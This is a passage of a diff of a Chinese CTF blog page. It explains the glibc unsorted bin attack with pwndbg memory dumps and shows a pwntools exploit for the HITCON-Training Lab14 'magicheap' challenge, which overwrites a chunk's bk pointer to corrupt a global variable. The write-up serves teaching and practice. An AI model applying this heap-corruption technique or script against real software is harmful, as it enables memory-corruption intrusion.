class="line">0x1e4060b0:     0x0000000000000000      0x0000000000000000</span><br><span class="line">0x1e4060c0:     0x0000000000000000      0x0000000000000000</span><br><span class="line">0x1e4060d0:     0x0000000000000000      0x0000000000000000</span><br><span class="line">0x1e4060e0:     0x0000000000000000      0x0000000000000000</span><br><span class="line">0x1e4060f0:     0x0000000000000000      0x0000000000000000</span><br><span class="line">0x1e406100:     0x0000000000000000      0x0000000000000000</span><br><span class="line">0x1e406110:     0x0000000000000000      0x0000000000000000</span><br><span class="line">0x1e406120:     0x0000000000000000      0x0000000000000000</span><br><span class="line">0x1e406130:     0x0000000000000000      0x0000000000000000</span><br><span class="line">0x1e406140:     0x0000000000000000      0x0000000000000000</span><br><span class="line"><span class="meta prompt_">pwndbg&gt;</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br></pre></td><td class="code"><pre><code class="hljs shell"><span class="hljs-meta prompt_">pwndbg&gt; </span><span class="language-bash">b 14</span><br>Breakpoint 1 at 0x40072f: file test.c, line 14.<br><span class="hljs-meta prompt_">pwndbg&gt; </span><span class="language-bash">r</span><br>Starting program: /home/ctf/CTF-Workspace/unsortedbin-attack/test<br>&amp;target_var and target_var:<br>0x7ffe4cb8d888: 0<br><br>The first chunk_addr at: 0x1e406010<br><br>......<br><span class="hljs-meta prompt_"></span><br><span class="hljs-meta prompt_">pwndbg&gt; </span><span class="language-bash">x/4gx 0x7ffe4cb8d888</span><br>0x7ffe4cb8d888: 0x0000000000000000      0x000000001e406010<br>0x7ffe4cb8d898: 0x29b6e71153467800      0x00000000004007f0<br><span class="hljs-meta prompt_">pwndbg&gt; </span><span class="language-bash">x/40gx 0x1e406010</span><br>0x1e406010:     0x0000000000000000      0x0000000000000000<br>0x1e406020:     0x0000000000000000      0x0000000000000000<br>0x1e406030:     0x0000000000000000      0x0000000000000000<br>0x1e406040:     0x0000000000000000      0x0000000000000000<br>0x1e406050:     0x0000000000000000      0x0000000000000000<br>0x1e406060:     0x0000000000000000      0x0000000000000000<br>0x1e406070:     0x0000000000000000      0x0000000000000000<br>0x1e406080:     0x0000000000000000      0x0000000000000000<br>0x1e406090:     0x0000000000000000      0x0000000000000000<br>0x1e4060a0:     0x0000000000000000      0x0000000000000000<br>0x1e4060b0:     0x0000000000000000      0x0000000000000000<br>0x1e4060c0:     0x0000000000000000      0x0000000000000000<br>0x1e4060d0:     0x0000000000000000      0x0000000000000000<br>0x1e4060e0:     0x0000000000000000      0x0000000000000000<br>0x1e4060f0:     0x0000000000000000      0x0000000000000000<br>0x1e406100:     0x0000000000000000      0x0000000000000000<br>0x1e406110:     0x0000000000000000      0x0000000000000000<br>0x1e406120:     0x0000000000000000      0x0000000000000000<br>0x1e406130:     0x0000000000000000      0x0000000000000000<br>0x1e406140:     0x0000000000000000      0x0000000000000000<br><span class="hljs-meta prompt_">pwndbg&gt;</span><br></code></pre></td></tr></table></figure>
 <p>接下来b 19</p>
-<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta prompt_">pwndbg&gt; </span><span class="language-bash">b 19</span></span><br><span class="line">Breakpoint 2 at 0x40076c: file test.c, line 19.</span><br><span class="line"><span class="meta prompt_">pwndbg&gt; </span><span class="language-bash">c</span></span><br><span class="line">Continuing.</span><br><span class="line">The first chunk_fd is 0x7f94a8840b78</span><br><span class="line"></span><br><span class="line">... </span><br><span class="line"><span class="meta prompt_"></span></span><br><span class="line"><span class="meta prompt_">pwndbg&gt; </span><span class="language-bash">x/60gx 0x1e406010</span></span><br><span class="line">0x1e406010:     0x00007f94a8840b78 [fd]     0x00007f94a8840b78 [bk]</span><br><span class="line">0x1e406020:     0x0000000000000000      0x0000000000000000</span><br></pre></td></tr></table></figure>
+<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><code class="hljs shell"><span class="hljs-meta prompt_">pwndbg&gt; </span><span class="language-bash">b 19</span><br>Breakpoint 2 at 0x40076c: file test.c, line 19.<br><span class="hljs-meta prompt_">pwndbg&gt; </span><span class="language-bash">c</span><br>Continuing.<br>The first chunk_fd is 0x7f94a8840b78<br><br>... <br><span class="hljs-meta prompt_"></span><br><span class="hljs-meta prompt_">pwndbg&gt; </span><span class="language-bash">x/60gx 0x1e406010</span><br>0x1e406010:     0x00007f94a8840b78 [fd]     0x00007f94a8840b78 [bk]<br>0x1e406020:     0x0000000000000000      0x0000000000000000<br></code></pre></td></tr></table></figure>
 <p>首先创建的 <code>chunk_500</code> 是为了使 <code>chunk_400</code> 被释放后挂进 <code>Unsorted bin</code> 链表中：释放一个不属于 fastbin 的chunk，并且该 chunk 不与 top chunk 相邻，该 chunk 会被首先放到 Unsorted bin 中</p>
 <p>可以观察到由于 <code>chunk_400</code> 是第一个被释放进 Unsorted bin 中的 chunk，所以 chunk_400 的 fd 指针和 bk 指针均指向 Unsorted bin addr（0x7f94a8840b78）</p>
 <p>接下来我们将断点下在第22行，完成p[1] &#x3D; (unsigned long)(&amp;target_var - 2);</p>
-<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta prompt_">pwndbg&gt; </span><span class="language-bash">b 22</span></span><br><span class="line">Breakpoint 3 at 0x4007a6: file test.c, line 22.</span><br><span class="line"><span class="meta prompt_">pwndbg&gt; </span><span class="language-bash">c</span></span><br><span class="line">Continuing.</span><br><span class="line">Now,The first chunk_fd is 0x7ffe4cb8d878</span><br><span class="line"></span><br><span class="line">...</span><br><span class="line"><span class="meta prompt_">pwndbg&gt; </span><span class="language-bash">x/60gx 0x1e406010</span></span><br><span class="line">0x1e406010:     0x00007f94a8840b78      0x00007ffe4cb8d878</span><br><span class="line">0x1e406020:     0x0000000000000000      0x0000000000000000</span><br><span class="line">0x1e406030:     0x0000000000000000      0x0000000000000000</span><br><span class="line">0x1e406040:     0x0000000000000000      0x0000000000000000</span><br><span class="line">0x1e406050:     0x0000000000000000      0x0000000000000000</span><br><span class="line">0x1e406060:     0x0000000000000000      0x0000000000000000</span><br></pre></td></tr></table></figure>
+<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><code class="hljs shell"><span class="hljs-meta prompt_">pwndbg&gt; </span><span class="language-bash">b 22</span><br>Breakpoint 3 at 0x4007a6: file test.c, line 22.<br><span class="hljs-meta prompt_">pwndbg&gt; </span><span class="language-bash">c</span><br>Continuing.<br>Now,The first chunk_fd is 0x7ffe4cb8d878<br><br>...<br><span class="hljs-meta prompt_">pwndbg&gt; </span><span class="language-bash">x/60gx 0x1e406010</span><br>0x1e406010:     0x00007f94a8840b78      0x00007ffe4cb8d878<br>0x1e406020:     0x0000000000000000      0x0000000000000000<br>0x1e406030:     0x0000000000000000      0x0000000000000000<br>0x1e406040:     0x0000000000000000      0x0000000000000000<br>0x1e406050:     0x0000000000000000      0x0000000000000000<br>0x1e406060:     0x0000000000000000      0x0000000000000000<br></code></pre></td></tr></table></figure>
 
 <p><code>p[1] = (unsigned long)(&amp;target_var - 2);</code> 这段代码其实修改的是 chunk_400 的 bk 指针，使其指向了 <code>target_var_addr - 0x10</code> 这一处地址</p>
 <blockquote>
 <p>为什么减去的是0x10，因为target_var 是unsigned long类型的，&amp;target_var - 2就意味着要减去两个地址位宽（8 + 8）<br>为什么要减去0x10，这是因为想将target_var所在地址作为一个fake_chunk的malloc地址，即fake_chunk的fd位置，减0x10的位置就是fake_chunk的块指针，这样才符合Unsorted bin双向链表的规则</p>
 </blockquote>
 <p>接下来我们将断点下在第23行，完成 <code>malloc(400)</code></p>
-<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta prompt_">pwndbg&gt; </span><span class="language-bash">b 23</span></span><br><span class="line">Breakpoint 4 at 0x4007b0: file test.c, line 23.</span><br><span class="line"><span class="meta prompt_">pwndbg&gt; </span><span class="language-bash">unsortedbin</span></span><br><span class="line">unsortedbin</span><br><span class="line">all [corrupted]</span><br><span class="line">FD: 0x1e406000 —▸ 0x7f94a8840b78 (main_arena+88) ◂— 0x1e406000</span><br><span class="line">BK: 0x1e406000 —▸ 0x7ffe4cb8d878 —▸ 0x1e406010 ◂— 0x0</span><br><span class="line"><span class="meta prompt_"></span></span><br><span class="line"><span class="meta prompt_">pwndbg&gt; </span><span class="language-bash">c</span></span><br><span class="line"></span><br><span class="line">......</span><br><span class="line"><span class="meta prompt_"></span></span><br><span class="line"><span class="meta prompt_">pwndbg&gt; </span><span class="language-bash">x/60gx 0x1e406010</span></span><br><span class="line">0x1e406010:     0x00007f94a8840b78      0x00007ffe4cb8d878</span><br><span class="line">0x1e406020:     0x0000000000000000      0x0000000000000000</span><br><span class="line">0x1e406030:     0x0000000000000000      0x0000000000000000</span><br><span class="line">0x1e406040:     0x0000000000000000      0x0000000000000000</span><br><span class="line">0x1e406050:     0x0000000000000000      0x0000000000000000</span><br><span class="line">0x1e406060:     0x0000000000000000      0x0000000000000000</span><br></pre></td></tr></table></figure>
+<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br></pre></td><td class="code"><pre><code class="hljs shell"><span class="hljs-meta prompt_">pwndbg&gt; </span><span class="language-bash">b 23</span><br>Breakpoint 4 at 0x4007b0: file test.c, line 23.<br><span class="hljs-meta prompt_">pwndbg&gt; </span><span class="language-bash">unsortedbin</span><br>unsortedbin<br>all [corrupted]<br>FD: 0x1e406000 —▸ 0x7f94a8840b78 (main_arena+88) ◂— 0x1e406000<br>BK: 0x1e406000 —▸ 0x7ffe4cb8d878 —▸ 0x1e406010 ◂— 0x0<br><span class="hljs-meta prompt_"></span><br><span class="hljs-meta prompt_">pwndbg&gt; </span><span class="language-bash">c</span><br><br>......<br><span class="hljs-meta prompt_"></span><br><span class="hljs-meta prompt_">pwndbg&gt; </span><span class="language-bash">x/60gx 0x1e406010</span><br>0x1e406010:     0x00007f94a8840b78      0x00007ffe4cb8d878<br>0x1e406020:     0x0000000000000000      0x0000000000000000<br>0x1e406030:     0x0000000000000000      0x0000000000000000<br>0x1e406040:     0x0000000000000000      0x0000000000000000<br>0x1e406050:     0x0000000000000000      0x0000000000000000<br>0x1e406060:     0x0000000000000000      0x0000000000000000<br></code></pre></td></tr></table></figure>
 <p>可以看到在重新申请一个malloc(400)后，chunk_400被重新启用了，与之伴随的就是fake_chunk的fd链接到Unsorted bin addr，也就是说taget_var变量中的值就变为了 <code>0x00007f94a8840b78</code> ，我们继续让程序执行完，我们看一下打印出来的结果：</p>
-<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta prompt_">pwndbg&gt; </span><span class="language-bash">c</span></span><br><span class="line">Continuing.</span><br><span class="line">target has been rewrite 0x7ffe4cb8d888: 0x7f94a8840b78</span><br><span class="line">[Inferior 1 (process 265) exited normally]</span><br><span class="line"><span class="meta prompt_">pwndbg&gt;</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs shell"><span class="hljs-meta prompt_">pwndbg&gt; </span><span class="language-bash">c</span><br>Continuing.<br>target has been rewrite 0x7ffe4cb8d888: 0x7f94a8840b78<br>[Inferior 1 (process 265) exited normally]<br><span class="hljs-meta prompt_">pwndbg&gt;</span><br></code></pre></td></tr></table></figure>
 <p>可以看到target_var变量中的值已经变为 <code>0x7f94a8840b78</code> </p>
-<p>以下几幅图重示上面的流程：<br><img data-src="/images/unsortedbin-attack/1.png"></p>
+<p>以下几幅图重示上面的流程：<br><img src="/images/unsortedbin-attack/1.png" srcset="/img/loading.gif" lazyload></p>
 <p>首先在没有任何chunk挂进Unsorted bin链表的时候，Unsorted bin的fd与bk指针均指向自身的chunk头（左图）。接下来，我们释放chunk_400，由于有chunk_500的原因，所以chunk_400会被挂进Unsorted bin中。那么chunk_400作为唯一一个被挂进Unsorted bin中的chunk，其fd与bk指针都会指向Unsorted bin的chunk头，Unsorted bin的fd和bk指针也会都指向chunk_400</p>
-<p><img data-src="/images/unsortedbin-attack/2.png"></p>
+<p><img src="/images/unsortedbin-attack/2.png" srcset="/img/loading.gif" lazyload></p>
 <p>在执行 <code>p[1] = (unsigned long)(&amp;target_var - 2)</code> 修改完chunk_400的bk指针后，bk链接的就是以 <code>target - 0x10</code> 为块头的fake_chunk了。这里需要注意的是，由于chunk_400现在还挂在Unsorted bin中，我们此时更改chunk_400的bk会导致corrupted</p>
-<p><img data-src="/images/unsortedbin-attack/3.png"><br>由于在上一个步骤中发生了corrupted，所以在重启chunk_400的时候，Unsorted bin的fd依然还会指向fake_chunk。但chunk_400已经被拿走了，此时fake_chunk就与Unsorted bin相邻了，所以fake_chunk作为Unsorted bin的后一个chunk，fake_chunk的fd指针（即target的值）就会执行Unsorted bin的块头。Unsorted bin的bk指针将会指向fake_chunk的块头</p>
+<p><img src="/images/unsortedbin-attack/3.png" srcset="/img/loading.gif" lazyload><br>由于在上一个步骤中发生了corrupted，所以在重启chunk_400的时候，Unsorted bin的fd依然还会指向fake_chunk。但chunk_400已经被拿走了，此时fake_chunk就与Unsorted bin相邻了，所以fake_chunk作为Unsorted bin的后一个chunk，fake_chunk的fd指针（即target的值）就会执行Unsorted bin的块头。Unsorted bin的bk指针将会指向fake_chunk的块头</p>
 <p>那么这样一来target中的值就从0变为了Unsorted bin的地址了</p>
 <p>总结一个流程：</p>
 <ol>
@@ -255,11 +630,11 @@ Rainie的碎碎念</title>
 <blockquote>
 <p>如果有点懵的话也可以看看这张图：</p>
 </blockquote>
-<p><img data-src="/images/unsortedbin-attack/4.png"></p>
-<h2 id="HITCON-Training-Lab14"><a href="#HITCON-Training-Lab14" class="headerlink" title="HITCON-Training Lab14"></a>HITCON-Training Lab14</h2><p><span class="exturl" data-url="aHR0cHM6Ly9naXRodWIuY29tL2N0Zi13aWtpL2N0Zi1jaGFsbGVuZ2VzL3RyZWUvbWFzdGVyL3B3bi9saW51eC91c2VyLW1vZGUvaGVhcC91bnNvcnRlZF9iaW5fYXR0YWNrL2hpdGNvbnRyYWluaW5nX2xhYjE0">download</span></p>
-<h3 id="Checksec"><a href="#Checksec" class="headerlink" title="Checksec"></a>Checksec</h3><figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta prompt_"># </span><span class="language-bash">ctf @ 646be31c85ae <span class="keyword">in</span> ~/CTF-Workspace/unsortedbin-attack/hitcontraining-lab14 [5:24:44]</span></span><br><span class="line"><span class="meta prompt_">$ </span><span class="language-bash">checksec magicheap</span></span><br><span class="line">[*] &#x27;/home/ctf/CTF-Workspace/unsortedbin-attack/hitcontraining-lab14/magicheap&#x27;</span><br><span class="line">    Arch:       amd64-64-little</span><br><span class="line">    RELRO:      Partial RELRO</span><br><span class="line">    Stack:      Canary found</span><br><span class="line">    NX:         NX enabled</span><br><span class="line">    PIE:        No PIE (0x400000)</span><br><span class="line">    Stripped:   No</span><br><span class="line"><span class="meta prompt_"></span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash">ctf @ 646be31c85ae <span class="keyword">in</span> ~/CTF-Workspace/unsortedbin-attack/hitcontraining-lab14 [5:24:47]</span></span><br><span class="line"><span class="meta prompt_">$ </span><span class="language-bash">file magicheap</span></span><br><span class="line">magicheap: ELF 64-bit LSB executable, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, for GNU/Linux 2.6.32, BuildID[sha1]=7dbbc580bc50d383c3d8964b8fa0e56dbda3b5f1, not stripped</span><br></pre></td></tr></table></figure>
+<p><img src="/images/unsortedbin-attack/4.png" srcset="/img/loading.gif" lazyload></p>
+<h2 id="HITCON-Training-Lab14"><a href="#HITCON-Training-Lab14" class="headerlink" title="HITCON-Training Lab14"></a>HITCON-Training Lab14</h2><p><a target="_blank" rel="noopener" href="https://github.com/ctf-wiki/ctf-challenges/tree/master/pwn/linux/user-mode/heap/unsorted_bin_attack/hitcontraining_lab14">download</a></p>
+<h3 id="Checksec"><a href="#Checksec" class="headerlink" title="Checksec"></a>Checksec</h3><figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><code class="hljs shell"><span class="hljs-meta prompt_"># </span><span class="language-bash">ctf @ 646be31c85ae <span class="hljs-keyword">in</span> ~/CTF-Workspace/unsortedbin-attack/hitcontraining-lab14 [5:24:44]</span><br><span class="hljs-meta prompt_">$ </span><span class="language-bash">checksec magicheap</span><br>[*] &#x27;/home/ctf/CTF-Workspace/unsortedbin-attack/hitcontraining-lab14/magicheap&#x27;<br>    Arch:       amd64-64-little<br>    RELRO:      Partial RELRO<br>    Stack:      Canary found<br>    NX:         NX enabled<br>    PIE:        No PIE (0x400000)<br>    Stripped:   No<br><span class="hljs-meta prompt_"></span><br><span class="hljs-meta prompt_"># </span><span class="language-bash">ctf @ 646be31c85ae <span class="hljs-keyword">in</span> ~/CTF-Workspace/unsortedbin-attack/hitcontraining-lab14 [5:24:47]</span><br><span class="hljs-meta prompt_">$ </span><span class="language-bash">file magicheap</span><br>magicheap: ELF 64-bit LSB executable, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, for GNU/Linux 2.6.32, BuildID[sha1]=7dbbc580bc50d383c3d8964b8fa0e56dbda3b5f1, not stripped<br></code></pre></td></tr></table></figure>
 
-<h3 id="静态分析"><a href="#静态分析" class="headerlink" title="静态分析"></a>静态分析</h3><p>本处省略静态分析过程内容，过程指北<span class="exturl" data-url="aHR0cHM6Ly9ibG9nLmNzZG4ubmV0L3FxXzQxMjAyMjM3L2FydGljbGUvZGV0YWlscy8xMTI1ODk4OTk=">hollk - 好好说话之Unsorted Bin Attack</span></p>
+<h3 id="静态分析"><a href="#静态分析" class="headerlink" title="静态分析"></a>静态分析</h3><p>本处省略静态分析过程内容，过程指北<a target="_blank" rel="noopener" href="https://blog.csdn.net/qq_41202237/article/details/112589899">hollk - 好好说话之Unsorted Bin Attack</a></p>
 <p>通过前面检查保护及静态分析阶段，我们得到了两个关键点：</p>
 <ul>
 <li>如果全局变量magic（0x6020C0）的数值大于4869(0x1305)就会触发程序中的system(“cat flag”)</li>
@@ -275,391 +650,610 @@ Rainie的碎碎念</title>
 </ol>
 <p>这样也就将*target 的值修改为了unsorted bin 链表的头结点的地址了，这个地址往往是非常大的一个正数。</p>
 <p>exp:</p>
-<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">#!/usr/bin/env python3</span></span><br><span class="line"><span class="comment"># -*- coding: utf-8 -*-</span></span><br><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"></span><br><span class="line">r = process(<span class="string">&#x27;./magicheap&#x27;</span>)</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">create_heap</span>(<span class="params">size, content</span>):</span><br><span class="line">    r.recvuntil(<span class="string">b&quot;:&quot;</span>)</span><br><span class="line">    r.sendline(<span class="string">b&quot;1&quot;</span>)</span><br><span class="line">    r.recvuntil(<span class="string">b&quot;:&quot;</span>)</span><br><span class="line">    r.sendline(<span class="built_in">str</span>(size).encode())</span><br><span class="line">    r.recvuntil(<span class="string">b&quot;:&quot;</span>)</span><br><span class="line">    r.sendline(content.encode() <span class="keyword">if</span> <span class="built_in">isinstance</span>(content, <span class="built_in">str</span>) <span class="keyword">else</span> content)</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">edit_heap</span>(<span class="params">idx, size, content</span>):</span><br><span class="line">    r.recvuntil(<span class="string">b&quot;:&quot;</span>)</span><br><span class="line">    r.sendline(<span class="string">b&quot;2&quot;</span>)</span><br><span class="line">    r.recvuntil(<span class="string">b&quot;:&quot;</span>)</span><br><span class="line">    r.sendline(<span class="built_in">str</span>(idx).encode())</span><br><span class="line">    r.recvuntil(<span class="string">b&quot;:&quot;</span>)</span><br><span class="line">    r.sendline(<span class="built_in">str</span>(size).encode())</span><br><span class="line">    r.recvuntil(<span class="string">b&quot;:&quot;</span>)</span><br><span class="line">    r.sendline(content.encode() <span class="keyword">if</span> <span class="built_in">isinstance</span>(content, <span class="built_in">str</span>) <span class="keyword">else</span> content)</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">del_heap</span>(<span class="params">idx</span>):</span><br><span class="line">    r.recvuntil(<span class="string">b&quot;:&quot;</span>)</span><br><span class="line">    r.sendline(<span class="string">b&quot;3&quot;</span>)</span><br><span class="line">    r.recvuntil(<span class="string">b&quot;:&quot;</span>)</span><br><span class="line">    r.sendline(<span class="built_in">str</span>(idx).encode())</span><br><span class="line"></span><br><span class="line">create_heap(<span class="number">0x20</span>, <span class="string">b&quot;dada&quot;</span>)  <span class="comment"># 0</span></span><br><span class="line">create_heap(<span class="number">0x80</span>, <span class="string">b&quot;dada&quot;</span>)  <span class="comment"># 1</span></span><br><span class="line"><span class="comment"># in order not to merge into top chunk</span></span><br><span class="line">create_heap(<span class="number">0x20</span>, <span class="string">b&quot;dada&quot;</span>)  <span class="comment"># 2</span></span><br><span class="line"></span><br><span class="line">del_heap(<span class="number">1</span>)</span><br><span class="line"></span><br><span class="line">magic = <span class="number">0x6020c0</span></span><br><span class="line">fd = <span class="number">0</span></span><br><span class="line">bk = magic - <span class="number">0x10</span></span><br><span class="line"></span><br><span class="line">edit_heap(<span class="number">0</span>, <span class="number">0x20</span> + <span class="number">0x20</span>, <span class="string">b&quot;a&quot;</span> * <span class="number">0x20</span> + p64(<span class="number">0</span>) + p64(<span class="number">0x91</span>) + p64(fd) + p64(bk))</span><br><span class="line">create_heap(<span class="number">0x80</span>, <span class="string">b&quot;dada&quot;</span>)  <span class="comment"># trigger unsorted bin attack</span></span><br><span class="line">r.recvuntil(<span class="string">b&quot;:&quot;</span>)</span><br><span class="line">r.sendline(<span class="string">b&quot;4869&quot;</span>)</span><br><span class="line">r.interactive()</span><br></pre></td></tr></table></figure>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br></pre></td><td class="code"><pre><code class="hljs python"><span class="hljs-comment">#!/usr/bin/env python3</span><br><span class="hljs-comment"># -*- coding: utf-8 -*-</span><br><span class="hljs-keyword">from</span> pwn <span class="hljs-keyword">import</span> *<br><br>r = process(<span class="hljs-string">&#x27;./magicheap&#x27;</span>)<br><br><span class="hljs-keyword">def</span> <span class="hljs-title function_">create_heap</span>(<span class="hljs-params">size, content</span>):<br>    r.recvuntil(<span class="hljs-string">b&quot;:&quot;</span>)<br>    r.sendline(<span class="hljs-string">b&quot;1&quot;</span>)<br>    r.recvuntil(<span class="hljs-string">b&quot;:&quot;</span>)<br>    r.sendline(<span class="hljs-built_in">str</span>(size).encode())<br>    r.recvuntil(<span class="hljs-string">b&quot;:&quot;</span>)<br>    r.sendline(content.encode() <span class="hljs-keyword">if</span> <span class="hljs-built_in">isinstance</span>(content, <span class="hljs-built_in">str</span>) <span class="hljs-keyword">else</span> content)<br><br><span class="hljs-keyword">def</span> <span class="hljs-title function_">edit_heap</span>(<span class="hljs-params">idx, size, content</span>):<br>    r.recvuntil(<span class="hljs-string">b&quot;:&quot;</span>)<br>    r.sendline(<span class="hljs-string">b&quot;2&quot;</span>)<br>    r.recvuntil(<span class="hljs-string">b&quot;:&quot;</span>)<br>    r.sendline(<span class="hljs-built_in">str</span>(idx).encode())<br>    r.recvuntil(<span class="hljs-string">b&quot;:&quot;</span>)<br>    r.sendline(<span class="hljs-built_in">str</span>(size).encode())<br>    r.recvuntil(<span class="hljs-string">b&quot;:&quot;</span>)<br>    r.sendline(content.encode() <span class="hljs-keyword">if</span> <span class="hljs-built_in">isinstance</span>(content, <span class="hljs-built_in">str</span>) <span class="hljs-keyword">else</span> content)<br><br><span class="hljs-keyword">def</span> <span class="hljs-title function_">del_heap</span>(<span class="hljs-params">idx</span>):<br>    r.recvuntil(<span class="hljs-string">b&quot;:&quot;</span>)<br>    r.sendline(<span class="hljs-string">b&quot;3&quot;</span>)<br>    r.recvuntil(<span class="hljs-string">b&quot;:&quot;</span>)<br>    r.sendline(<span class="hljs-built_in">str</span>(idx).encode())<br><br>create_heap(<span class="hljs-number">0x20</span>, <span class="hljs-string">b&quot;dada&quot;</span>)  <span 